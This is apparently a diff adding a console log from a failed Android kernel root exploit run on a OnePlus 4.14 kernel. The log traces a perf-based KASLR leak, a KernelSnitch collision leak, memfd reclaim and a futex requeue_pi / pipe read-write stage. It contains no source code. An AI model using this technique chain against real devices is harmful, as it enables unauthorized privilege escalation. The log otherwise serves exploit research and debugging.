@@ -1,0 +1,137 @@
+[13:19:08.707] [+] preload starting pid=7661
+
+[13:19:08.709] uid_before=2000 gid=2000 euid=2000
+
+[32m[+] [0mpreload starting pid=7661
+[32m[+] [0mstartup context pid=7661 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[13:19:08.712] [+] startup context pid=7661 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[32m[+] [0mstartup limits pid=7661 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+[13:19:08.715] [+] startup limits pid=7661 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+
+[32m[+] [0mbuild config pid=7661 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+[32m[+] [0mp0 profile pid=7661 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+[13:19:08.717] [+] build config pid=7661 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+
+[13:19:08.718] [+] p0 profile pid=7661 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+
+[33m[*] [0mperf sample ip=ffffff8a88182ed0
+[13:19:08.815] [*] perf sample ip=ffffff8a88182ed0
+
+[33m[*] [0mperf sample ip=ffffff8a8817c3f8
+[13:19:08.819] [*] perf sample ip=ffffff8a8817c3f8
+
+[33m[*] [0mperf sample ip=ffffff8a8817e8f8
+[13:19:08.821] [*] perf sample ip=ffffff8a8817e8f8
+
+[33m[*] [0mperf sample ip=ffffff8a8818195c
+[13:19:08.822] [*] perf sample ip=ffffff8a8818195c
+
+[33m[*] [0mperf sample ip=ffffff8a88083cd4
+[13:19:08.824] [*] perf sample ip=ffffff8a88083cd4
+
+[33m[*] [0mperf sample ip=ffffff8a88083cd4
+[13:19:08.826] [*] perf sample ip=ffffff8a88083cd4
+
+[33m[*] [0mperf sample ip=ffffff8a88181964
+[13:19:08.828] [*] perf sample ip=ffffff8a88181964
+
+[33m[*] [0mperf sample ip=ffffff8a8817e5dc
+[13:19:08.829] [*] perf sample ip=ffffff8a8817e5dc
+
+[33m[*] [0mperf kaslr head=32752 tail=0 samples=2043
+[13:19:08.831] [*] perf kaslr head=32752 tail=0 samples=2043
+
+[33m[*] [0mperf kaslr votes=588 slide=0000000a80000000
+[13:19:08.832] [*] perf kaslr votes=588 slide=0000000a80000000
+
+[32m[+] [0mperf-kaslr-ok pid=7661 base=ffffff8a88080000 slide=0000000a80000000
+[13:19:08.834] [+] perf-kaslr-ok pid=7661 base=ffffff8a88080000 slide=0000000a80000000
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[13:19:11.045] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[13:19:12.643] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007899fff0e0
+[13:19:12.647] [*] target    0000007899fff0e0
+
+[33m[*] [0m  00000065a9d72960
+[13:19:14.743] [*]   00000065a9d72960
+
+[33m[*] [0m  00000065abf206d0
+[13:19:20.602] [*]   00000065abf206d0
+
+[33m[*] [0m  00000065aca96280
+[13:19:23.033] [*]   00000065aca96280
+
+[33m[*] [0m  00000065ad54a820
+[13:19:25.369] [*]   00000065ad54a820
+
+[33m[*] [0m  00000065adc8b228
+[13:19:27.178] [*]   00000065adc8b228
+
+[33m[*] [0mfound 5 collisisons
+[13:19:27.181] [*] found 5 collisisons
+
+[33m[*] [0mPERF_MM_MATCH=ffffffc0f0cf2a00
+[13:19:29.898] [*] PERF_MM_MATCH=ffffffc0f0cf2a00
+
+[33m[*] [0mKernelSnitch child mm=ffffffc0f0cf2a00
+[13:19:29.909] [*] KernelSnitch child mm=ffffffc0f0cf2a00
+
+[33m[*] [0mprepare page base=ffffffc0f0cf0000 leaked=ffffffc0f0cf2a00 mode=0
+[13:19:29.911] [*] prepare page base=ffffffc0f0cf0000 leaked=ffffffc0f0cf2a00 mode=0
+
+[33m[*] [0mprepare reclaim close memfd leak=1407
+[13:19:29.918] [*] prepare reclaim close memfd leak=1407
+
+[33m[*] [0mprepare reclaim sends done
+[13:19:29.920] [*] prepare reclaim sends done
+
+[33m[*] [0mdone
+[13:19:29.924] [*] done
+
+[33m[*] [0mperf task cand=ffffff8a8935ee40 votes=152
+[13:19:32.793] [*] perf task cand=ffffff8a8935ee40 votes=152
+
+[33m[*] [0mmain route start page_base=ffffffc0f0cf0000 fake_lock=ffffffc0f0cf04d0 fake_w0=ffffffc0f0cf13a0 task=ffffff8a8935ee50 init_cred=4141414141414141
+[13:19:32.797] [*] main route start page_base=ffffffc0f0cf0000 fake_lock=ffffffc0f0cf04d0 fake_w0=ffffffc0f0cf13a0 task=ffffff8a8935ee50 init_cred=4141414141414141
+
+[33m[*] [0mblocked waiter signal ret=0 errno=0 tid=13304
+[33m[*] [0msigframe uc=0x75a9500a40 base=0x75a9500c10 off=0 magic=46508001 k_b8=0x75a9500af8 m_b8=99905524 k_1d0=0x75a9500c10 m_1d0=46508001
+[13:19:32.902] [*] blocked waiter signal ret=0 errno=0 tid=13304
+
+[13:19:32.903] [*] sigframe uc=0x75a9500a40 base=0x75a9500c10 off=0 magic=46508001 k_b8=0x75a9500af8 m_b8=99905524 k_1d0=0x75a9500c10 m_1d0=46508001
+
+[33m[*] [0mrequeue_pi ret=1 errno=0 f_wait=0
+[13:19:32.937] [*] requeue_pi ret=1 errno=0 f_wait=0
+
+[33m[*] [0mwait_requeue_pi ret=0 errno=0
+[13:19:35.802] [*] wait_requeue_pi ret=0 errno=0
+
+[33m[*] [0mpselect returned attempt=1 ret=127 errno=0 calls=7376 success=7376 delay=50000
+[13:19:35.826] [*] pselect returned attempt=1 ret=127 errno=0 calls=7376 success=7376 delay=50000
+
+[33m[*] [0mpselect route done calls=7376 success=7376 step=0 errno=0
+[13:19:35.826] [*] pselect route done calls=7376 success=7376 step=0 errno=0
+
+[33m[*] [0mghost disarm ret=-1 errno=110
+[13:19:35.826] [*] ghost disarm ret=-1 errno=110
+
+[33m[*] [0msigroute done calls=7376 success=7376 cfi_done=0
+[33m[*] [0mcomm probe comm=id
+[13:19:35.836] [*] sigroute done calls=7376 success=7376 cfi_done=0
+
+[13:19:35.836] [*] comm probe comm=id
+
+[13:19:35.836] [+] pipe-physrw-summary pid=7661 done=0 root=0 kaslr=1 base=ffffff8a88080000 slide=0000000a80000000
+
+[32m[+] [0mpipe-physrw-summary pid=7661 done=0 root=0 kaslr=1 base=ffffff8a88080000 slide=0000000a80000000
+[32m[+] [0mpipe physrw pid=7661 done=0 root=0 kaslr=1 read_ok=0 write_ok=0 rw64=0/0 uid=4294967295->4294967295 sid=4294967295/4294967295->4294967295/4294967295 selinux=255->255 setgid=-1 setuid=-1 setenforce=-1/0
+[13:19:35.836] [+] pipe physrw pid=7661 done=0 root=0 kaslr=1 read_ok=0 write_ok=0 rw64=0/0 uid=4294967295->4294967295 sid=4294967295/4294967295->4294967295/4294967295 selinux=255->255 setgid=-1 setuid=-1 setenforce=-1/0
+
+uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_stats),3009(readproc),3011(uhid) context=u:r:shell:s0
+[13:19:40.838] exploit finished rc=0 uid_after=2000 euid_after=2000 root=NO
+
